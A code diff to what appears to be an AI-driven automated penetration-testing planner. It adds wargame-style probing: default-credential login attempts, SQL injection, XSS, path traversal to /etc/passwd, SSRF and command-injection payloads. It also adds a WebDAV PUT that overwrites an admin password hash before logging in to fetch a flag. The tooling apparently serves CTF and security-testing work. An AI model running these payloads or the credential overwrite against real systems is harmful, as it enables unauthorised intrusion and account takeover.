@@ -2,6 +2,7 @@ from __future__ import annotations
 
 from dataclasses import dataclass, field
 import ast
+import hashlib
 import json
 import os
 from pathlib import Path
@@ -10,6 +11,7 @@ import shlex
 from typing import Any
 from urllib.parse import urlparse
 from urllib.parse import urljoin
+from urllib.parse import parse_qsl
 from string import Formatter
 
 from sage.llm.client import LLMClient
@@ -1094,6 +1096,118 @@ class AdaptivePlannerSelfCorrection:
         return False
 
     @staticmethod
+    def _field_names(form: dict[str, Any]) -> list[str]:
+        return [str(field) for field in form.get("fields", []) if isinstance(field, str) and str(field).strip()]
+
+    @staticmethod
+    def _baseline_value_for_field(field: str) -> str:
+        lowered = field.lower()
+        if "pass" in lowered:
+            return "admin"
+        if any(token in lowered for token in ("user", "login", "email", "account")):
+            return "admin"
+        if lowered in {"id", "uid", "idx", "no", "num", "page"} or lowered.endswith("_id"):
+            return "1"
+        if any(token in lowered for token in ("url", "uri", "next", "redirect", "return", "callback")):
+            return "http://127.0.0.1/"
+        if any(token in lowered for token in ("file", "path", "page", "template")):
+            return "index"
+        if any(token in lowered for token in ("host", "ip", "domain")):
+            return "127.0.0.1"
+        return "sage"
+
+    @classmethod
+    def _form_payload_variants(
+        cls,
+        form: dict[str, Any],
+        tags: set[str],
+        instruction: str,
+    ) -> list[tuple[str, dict[str, str]]]:
+        fields = cls._field_names(form)
+        if not fields:
+            return []
+        lowered_instruction = (instruction or "").lower()
+        variants: list[tuple[str, dict[str, str]]] = []
+        base = {field: cls._baseline_value_for_field(field) for field in fields}
+        low_fields = {field.lower(): field for field in fields}
+        username_field = next(
+            (field for field in fields if any(token in field.lower() for token in ("user", "login", "email", "account"))),
+            "",
+        )
+        password_field = next((field for field in fields if "pass" in field.lower()), "")
+
+        if any("pass" in field.lower() for field in fields) and any(
+            token in " ".join(low_fields) for token in ("user", "login", "email", "account")
+        ):
+            variants.append(("single default credential probe", dict(base)))
+            if username_field and password_field:
+                for username, password in (("guest", "guest"), ("test", "test"), ("user", "user")):
+                    credential_probe = dict(base)
+                    credential_probe[username_field] = username
+                    credential_probe[password_field] = password
+                    variants.append((f"default credential probe {username}/{password}", credential_probe))
+
+        searchable = [field for field in fields if any(token in field.lower() for token in ("q", "query", "search", "keyword", "name", "title", "content", "comment", "msg"))]
+        identifier = [field for field in fields if field.lower() in {"id", "uid", "idx", "no", "num"} or field.lower().endswith("_id")]
+        fileish = [field for field in fields if any(token in field.lower() for token in ("file", "path", "page", "template", "view"))]
+        urlish = [field for field in fields if any(token in field.lower() for token in ("url", "uri", "next", "redirect", "return", "callback", "host", "ip", "domain"))]
+        commandish = [field for field in fields if any(token in field.lower() for token in ("cmd", "command", "host", "ip", "domain", "ping"))]
+
+        if searchable:
+            reflected = dict(base)
+            reflected[searchable[0]] = "SAGE_REFLECT_7x7"
+            variants.append(("reflection marker probe", reflected))
+        if searchable or identifier or "sqli" in tags or "sql" in lowered_instruction:
+            target_field = (identifier or searchable or fields)[0]
+            payload = dict(base)
+            payload[target_field] = "' OR '1'='1"
+            variants.append(("SQL parser reachability probe", payload))
+        if searchable or "xss" in tags:
+            target_field = (searchable or fields)[0]
+            payload = dict(base)
+            payload[target_field] = "<svg/onload=alert(1)>"
+            variants.append(("XSS reflection probe", payload))
+        if fileish or "lfi" in lowered_instruction or "file" in lowered_instruction:
+            target_field = (fileish or fields)[0]
+            payload = dict(base)
+            payload[target_field] = "../../../../etc/passwd"
+            variants.append(("file read probe", payload))
+        if urlish or "ssrf" in lowered_instruction or "redirect" in lowered_instruction:
+            target_field = (urlish or fields)[0]
+            payload = dict(base)
+            payload[target_field] = "http://127.0.0.1:80/"
+            variants.append(("SSRF/open-redirect probe", payload))
+        if commandish or "command" in lowered_instruction or "rce" in lowered_instruction:
+            target_field = (commandish or fields)[0]
+            payload = dict(base)
+            payload[target_field] = "127.0.0.1; id"
+            variants.append(("command injection marker probe", payload))
+
+        deduped: list[tuple[str, dict[str, str]]] = []
+        seen: set[str] = set()
+        for rationale, payload in variants:
+            signature = json.dumps(payload, sort_keys=True, ensure_ascii=True)
+            if signature in seen:
+                continue
+            seen.add(signature)
+            deduped.append((rationale, payload))
+        return deduped
+
+    @classmethod
+    def _query_payload_variants(
+        cls,
+        endpoint: str,
+        tags: set[str],
+        instruction: str,
+    ) -> list[tuple[str, dict[str, str]]]:
+        parsed = urlparse(endpoint)
+        params = [key for key, _ in parse_qsl(parsed.query, keep_blank_values=True)]
+        if not params:
+            return []
+        pseudo_form = {"fields": params}
+        return cls._form_payload_variants(pseudo_form, tags=tags, instruction=instruction)
+
+    @staticmethod
     def _repo_seed_queries() -> list[str]:
         return [
             "auth",
@@ -1110,6 +1224,10 @@ class AdaptivePlannerSelfCorrection:
             "sql",
             "deserialize",
         ]
+
+    @staticmethod
+    def _wargame_probe_paths() -> list[str]:
+        return ["/flag.php", "/flag", "/flag.txt", "/admin.php"]
 
     def bootstrap_plan(
         self,
@@ -1216,6 +1334,16 @@ class AdaptivePlannerSelfCorrection:
                 plan.append({"tool": "naabu", "target": host, "params": {}, "time_based": True})
             plan.append({"tool": "httpx", "target": web_target, "params": {}, "time_based": True})
             plan.append({"tool": "http_request", "target": web_target, "params": {"method": "GET", "url": web_target}, "time_based": True})
+            if "wargame" in tags:
+                for path in self._wargame_probe_paths():
+                    plan.append(
+                        {
+                            "tool": "http_request",
+                            "target": web_target,
+                            "params": {"method": "GET", "path": path},
+                            "time_based": True,
+                        }
+                    )
             if scan_mode == "deep" or "browser" in tags:
                 plan.append({"tool": "browser_visit", "target": web_target, "params": {"path": "/"}, "time_based": True})
             if scan_mode == "deep":
@@ -1357,9 +1485,27 @@ class AdaptivePlannerSelfCorrection:
                 return llm_repo_steps
             return next_steps
         host, web_target, _ = self._normalize_targets(str(step.get("target", "")))
+        parsed_web_target = urlparse(web_target)
+        if parsed_web_target.scheme and parsed_web_target.netloc:
+            web_target = f"{parsed_web_target.scheme}://{parsed_web_target.netloc}/"
         scan_mode = (scan_mode or "balanced").strip().lower()
         tags = self._instruction_tags(instruction)
         obs_types = {str(item.get("type", "")) for item in observations}
+        obs_values = {str(item.get("value", "")) for item in observations}
+        http_budget_limit = 5 if profile == "exploit" or scan_mode == "deep" or "wargame" in tags else 3
+        active_validation = profile in {"normal", "exploit"} or scan_mode == "deep" or bool(tags & {"wargame", "xss", "sqli"})
+        kg_findings = []
+        if kg and hasattr(kg, "summary"):
+            try:
+                kg_findings = list((kg.summary() or {}).get("top_findings", []) or [])
+            except Exception:
+                kg_findings = []
+        kg_values_by_type: dict[str, list[str]] = {}
+        for item in kg_findings:
+            item_type = str(item.get("type", "") or "")
+            item_value = str(item.get("value", "") or "")
+            if item_type and item_value:
+                kg_values_by_type.setdefault(item_type, []).append(item_value)
 
         def _same_origin(value: str) -> bool:
             endpoint_host, _, _ = self._normalize_targets(value)
@@ -1491,10 +1637,95 @@ class AdaptivePlannerSelfCorrection:
                         scheduled += 1
                     continue
 
+        def _source_directed_webdav_followups(next_steps: list[dict]) -> None:
+            if "wargame" not in tags and profile != "exploit":
+                return
+            source_hints = kg_values_by_type.get("source_hint", [])
+            credential_hints = kg_values_by_type.get("credential", [])
+            dav_paths = [
+                value.split(":", 1)[1]
+                for value in source_hints
+                if value.startswith("webdav_enabled:")
+            ]
+            if not dav_paths:
+                return
+            admin_hash_records = [
+                value
+                for value in credential_hints
+                if value.startswith("sha256:admin:")
+            ]
+            if not admin_hash_records:
+                return
+            dav_path = dav_paths[0] or "/"
+            if not dav_path.startswith("/"):
+                dav_path = "/" + dav_path
+            new_password = "SageWargame!2026"
+            new_hash = hashlib.sha256(new_password.encode("utf-8")).hexdigest()
+            overwrite_path = urljoin(web_target.rstrip("/") + "/", dav_path.strip("/") + "/admin.json")
+            login_url = urljoin(web_target.rstrip("/") + "/", "login.php")
+            _push_http(
+                next_steps,
+                web_target,
+                {
+                    "sequence": [
+                        {
+                            "method": "PUT",
+                            "url": overwrite_path,
+                            "headers": {"Content-Type": "application/json"},
+                            "data": json.dumps({"id": "admin", "password": new_hash}, ensure_ascii=True),
+                        },
+                        {
+                            "method": "POST",
+                            "url": login_url,
+                            "data": {"username": "admin", "password": new_password},
+                        },
+                        {
+                            "method": "GET",
+                            "path": "/flag.php",
+                            "params": {"_sage_auth_probe": "1"},
+                        },
+                    ]
+                },
+            )
+            return
+
         def _step_signature(step_item: dict) -> str:
             tool_name = str(step_item.get("tool", ""))
             target_name = str(step_item.get("target", ""))
             params_value = step_item.get("params", {})
+            if tool_name == "http_request" and isinstance(params_value, dict):
+                method = str(params_value.get("method", "GET")).upper()
+                url = str(params_value.get("url", "") or "").strip()
+                path = str(params_value.get("path", "") or "").strip()
+                if not url and path:
+                    if path.startswith(("http://", "https://")):
+                        url = path
+                    else:
+                        url = urljoin(target_name.rstrip("/") + "/", path.lstrip("/"))
+                if url:
+                    parsed = urlparse(url)
+                    canonical_url = f"{parsed.scheme}://{parsed.netloc}{parsed.path or '/'}"
+                    signature_payload = {
+                        "method": method,
+                        "url": canonical_url,
+                        "params": params_value.get("params", {}),
+                        "data": params_value.get("data", {}),
+                        "json": params_value.get("json", {}),
+                    }
+                    try:
+                        params_text = json.dumps(signature_payload, sort_keys=True, ensure_ascii=True)
+                    except TypeError:
+                        params_text = str(signature_payload)
+                    return f"{tool_name}|{params_text}"
+            if tool_name == "browser_visit" and isinstance(params_value, dict):
+                url = str(params_value.get("url", "") or "").strip()
+                path = str(params_value.get("path", "") or "").strip()
+                if not url and path:
+                    url = urljoin(target_name.rstrip("/") + "/", path.lstrip("/"))
+                if url:
+                    parsed = urlparse(url)
+                    canonical_url = f"{parsed.scheme}://{parsed.netloc}{parsed.path or '/'}"
+                    return f"{tool_name}|{canonical_url}"
             try:
                 params_text = json.dumps(params_value, sort_keys=True, ensure_ascii=True)
             except TypeError:
@@ -1528,7 +1759,7 @@ class AdaptivePlannerSelfCorrection:
             return used < limit
 
         def _push_http(next_steps: list[dict], target: str, request_payload: dict) -> None:
-            if not _heuristic_budget_remaining(next_steps, {"http_request", "form_submit"}, limit=2):
+            if not _heuristic_budget_remaining(next_steps, {"http_request", "form_submit"}, limit=http_budget_limit):
                 return
             signature_payload = dict(request_payload)
             if str(signature_payload.get("method", "GET")).upper() == "GET" and signature_payload.get("url"):
@@ -1545,8 +1776,12 @@ class AdaptivePlannerSelfCorrection:
                 )
             rendered_step["planner_source"] = "heuristic"
             rendered_step["planner_rationale"] = f"structured HTTP follow-up after {tool} exit={exit_code}"
+            rendered_signature = _step_signature(rendered_step)
+            if rendered_signature in completed or rendered_signature in pending:
+                return
             next_steps.append(rendered_step)
             pending.add(pending_signature)
+            pending.add(rendered_signature)
 
         def _push_mcp(next_steps: list[dict], target: str, method_name: str, params: dict[str, Any] | None = None) -> None:
             signature = json.dumps(
@@ -1579,7 +1814,7 @@ class AdaptivePlannerSelfCorrection:
             return candidates
 
         def _push_form(next_steps: list[dict], target: str, request_payload: dict) -> None:
-            if not _heuristic_budget_remaining(next_steps, {"http_request", "form_submit"}, limit=2):
+            if not _heuristic_budget_remaining(next_steps, {"http_request", "form_submit"}, limit=http_budget_limit):
                 return
             signature = json.dumps({"tool": "form_submit", "target": target, "request": request_payload}, sort_keys=True, ensure_ascii=True)
             pending_signature = f"form_submit:{signature}"
@@ -1593,8 +1828,12 @@ class AdaptivePlannerSelfCorrection:
                 )
             rendered_step["planner_source"] = "heuristic"
             rendered_step["planner_rationale"] = f"form re-submission follow-up after {tool} exit={exit_code}"
+            rendered_signature = _step_signature(rendered_step)
+            if rendered_signature in completed or rendered_signature in pending:
+                return
             next_steps.append(rendered_step)
             pending.add(pending_signature)
+            pending.add(rendered_signature)
 
         def _push_browser(next_steps: list[dict], target: str, request_payload: dict) -> None:
             if not _heuristic_budget_remaining(next_steps, {"browser_visit"}, limit=1):
@@ -1613,8 +1852,12 @@ class AdaptivePlannerSelfCorrection:
                 )
             rendered_step["planner_source"] = "heuristic"
             rendered_step["planner_rationale"] = f"browser rendering follow-up after {tool} exit={exit_code}"
+            rendered_signature = _step_signature(rendered_step)
+            if rendered_signature in completed or rendered_signature in pending:
+                return
             next_steps.append(rendered_step)
             pending.add(pending_signature)
+            pending.add(rendered_signature)
 
         target_for_llm = str(step.get("target", "")) or web_target
         current_step_url = self._step_url(step)
@@ -1662,7 +1905,24 @@ class AdaptivePlannerSelfCorrection:
                     parsed_form = self._safe_json_structure(item.get("value", ""))
                     if isinstance(parsed_form, dict):
                         forms.append(parsed_form)
+                _source_directed_webdav_followups(next_steps)
                 _endpoint_validation_followups(next_steps, endpoints, forms, limit=2)
+                if active_validation:
+                    for endpoint in endpoints[:5]:
+                        if not _same_origin(endpoint):
+                            continue
+                        for rationale, payload in self._query_payload_variants(endpoint, tags=tags, instruction=instruction)[:2]:
+                            _push_http(
+                                next_steps,
+                                endpoint,
+                                {
+                                    "method": "GET",
+                                    "url": endpoint,
+                                    "params": payload,
+                                },
+                            )
+                            if not _heuristic_budget_remaining(next_steps, {"http_request", "form_submit"}, limit=http_budget_limit):
+                                break
                 if "endpoint" in obs_types and scan_mode in {"balanced", "deep"}:
                     _push(next_steps, "katana", web_target)
                     if any(self._endpoint_priority(endpoint)[0] <= -4 for endpoint in endpoints):
@@ -1697,10 +1957,30 @@ class AdaptivePlannerSelfCorrection:
                     auth_targets = [endpoint for endpoint in endpoints if any(token in endpoint.lower() for token in ("login", "signin", "auth"))]
                     for endpoint in auth_targets[:2]:
                         _push_http(next_steps, endpoint, {"method": "GET", "url": endpoint})
+                if "wargame" in tags and (
+                    "valid_credentials_found" in obs_values
+                    or any(value.startswith("login_success:") for value in obs_values)
+                ):
+                    for path in self._wargame_probe_paths()[:3]:
+                        _push_http(next_steps, web_target, {"method": "GET", "path": path, "params": {"_sage_auth_probe": "1"}})
                 for form in forms[:3]:
                     fields = [str(field) for field in form.get("fields", []) if isinstance(field, str)]
                     action = str(form.get("action", "") or web_target)
                     method = str(form.get("method", "GET")).upper()
+                    if active_validation:
+                        for rationale, payload in self._form_payload_variants(form, tags=tags, instruction=instruction)[:3]:
+                            _push_form(
+                                next_steps,
+                                action,
+                                {
+                                    "source_url": str(form.get("source_url", web_target)),
+                                    "action": action,
+                                    "method": method,
+                                    "fields": payload,
+                                },
+                            )
+                            if not _heuristic_budget_remaining(next_steps, {"http_request", "form_submit"}, limit=http_budget_limit):
+                                break
                     low_fields = [field.lower() for field in fields]
                     if any(name in low_fields for name in ("q", "query", "search", "id")):
                         submit_fields: dict[str, str] = {}
@@ -1762,6 +2042,12 @@ class AdaptivePlannerSelfCorrection:
                 if "exposure" in obs_types and scan_mode in {"balanced", "deep"}:
                     _push(next_steps, "katana", web_target)
             elif tool == "form_submit":
+                if "wargame" in tags and (
+                    "valid_credentials_found" in obs_values
+                    or any(value.startswith("login_success:") for value in obs_values)
+                ):
+                    for path in self._wargame_probe_paths()[:3]:
+                        _push_http(next_steps, web_target, {"method": "GET", "path": path, "params": {"_sage_auth_probe": "1"}})
                 if "reflection" in obs_types and "xss" in tags:
                     _push(next_steps, "dalfox", web_target)
                 if "parameter" in obs_types and "sqli" in tags and profile in {"normal", "exploit"}:
